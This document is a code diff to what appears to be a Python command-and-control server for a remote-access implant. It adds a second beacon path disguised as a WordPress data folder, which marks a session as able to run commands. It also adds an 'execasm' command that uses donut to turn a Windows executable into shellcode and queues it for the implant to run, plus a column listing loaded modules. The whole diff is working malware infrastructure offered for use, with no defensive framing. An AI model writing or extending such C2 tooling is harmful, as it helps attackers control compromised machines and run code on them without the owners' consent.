@@ -81,6 +81,7 @@ def _alloc_session_id():
 
 
 BEACON_PATH = '/share/wp-content/files/'
+PIPES_PATH = '/share/wp-content/data'
 RESULTS_PATH = '///results'
 UPLOAD_PATH = '/post/data/upload'
 INDEX_FILE = 'index.html'
@@ -201,7 +202,8 @@ def _parse_fingerprint(session, output):
 
 class C2Handler(http.server.SimpleHTTPRequestHandler):
     def do_GET(self):
-        if self.path == BEACON_PATH:
+        if self.path in (BEACON_PATH, PIPES_PATH):
+            is_pipes = (self.path == PIPES_PATH)
             client_ip = self.client_address[0]
             new_session = False
             with SESSION_LOCK:
@@ -211,8 +213,12 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     session = Session(sid, client_ip, disp)
                     SESSIONS[sid] = session
                     new_session = True
+                if is_pipes and 'pipes' not in session.loaded_modules:
+                    session.loaded_modules.add('pipes')
+                    session.cmd_capable = True
             if new_session:
-                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ [/grey58][red3]☼[/red3] [grey58]{session.display_id}: [/grey58][sky_blue2]{client_ip}\n[/sky_blue2]")
+                label = '[sky_blue2]pipes[/sky_blue2]' if is_pipes else '[grey58]stager[/grey58]'
+                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ [/grey58][red3]☼[/red3] [grey58]{session.display_id}: [/grey58][sky_blue2]{client_ip}[/sky_blue2] {label}\n")
                 if hasattr(C2Handler, '_pt_completer') and C2Handler._pt_completer:
                     C2Handler._pt_completer.words = (
                         COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
@@ -362,7 +368,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-COMMANDS = ['mice', 'sessions', 'use', 'back', 'modules', 'task', 'download', 'help', 'q']
+COMMANDS = ['mice', 'sessions', 'use', 'back', 'modules', 'task', 'execasm', 'download', 'help', 'q']
 
 class MouseLexer(Lexer):
     def lex_document(self, document):
@@ -438,9 +444,11 @@ def command_input_thread():
                 table.add_column("Locale", style="grey74")
                 table.add_column("IP", style="grey74")
                 table.add_column("Seen", style="sky_blue2")
+                table.add_column("Loaded", style="grey50")
                 for s in SESSIONS.values():
                     last_seen = time.time() - s.last_checkin
-                    table.add_row(s.display_id, s.hostname or '-', s.user or '-', s.os or '-', s.locale or '-', s.ip, f"{last_seen:.0f}s")
+                    loaded = ' '.join(sorted(s.loaded_modules)) if s.loaded_modules else '-'
+                    table.add_row(s.display_id, s.hostname or '-', s.user or '-', s.os or '-', s.locale or '-', s.ip, f"{last_seen:.0f}s", loaded)
                 console.print(table)
                 continue
 
@@ -536,7 +544,36 @@ def command_input_thread():
                 console.print(f"[𝒊] Queued: {base_cmd}", style="grey50")
                 continue
 
-            if base_cmd == 'task':
+            if base_cmd == 'execasm':
+                if len(parts) < 2:
+                    console.print("[-] Usage: execasm <path.exe>", style="red")
+                else:
+                    exe_path = parts[1]
+                    if not os.path.exists(exe_path):
+                        console.print(f"[-] File not found: {exe_path}", style="red")
+                    else:
+                        import subprocess, tempfile
+                        donut_script = os.path.join(_MOUSE_DIR, 'helpers', 'server', 'generate', 'donut.go')
+                        tmp_bin = tempfile.mktemp(suffix='.bin')
+                        tmp_staged = tempfile.mktemp(suffix='.bin')
+                        try:
+                            r = subprocess.run(
+                                ['go', 'run', donut_script, exe_path, tmp_bin, '--arch', 'x64'],
+                                capture_output=True, text=True
+                            )
+                            if r.returncode != 0 or not os.path.exists(tmp_bin):
+                                console.print(f"[-] donut failed: {r.stderr.strip()}", style="red")
+                            else:
+                                payload = open(tmp_bin, 'rb').read()
+                                with open(tmp_staged, 'wb') as f:
+                                    f.write(b'\xfd' + payload)
+                                os.unlink(tmp_bin)
+                                session.task_queue.append(tmp_staged)
+                                console.print(f"[𝒊] Queued execasm: {exe_path} ({len(payload)+1} bytes)", style="grey50")
+                        except FileNotFoundError:
+                            console.print("[-] go not found in PATH", style="red")
+
+            elif base_cmd == 'task':
                 if len(cmd) > 5:
                     task_file = cmd[5:].strip()
                     session.task_queue.append(task_file)
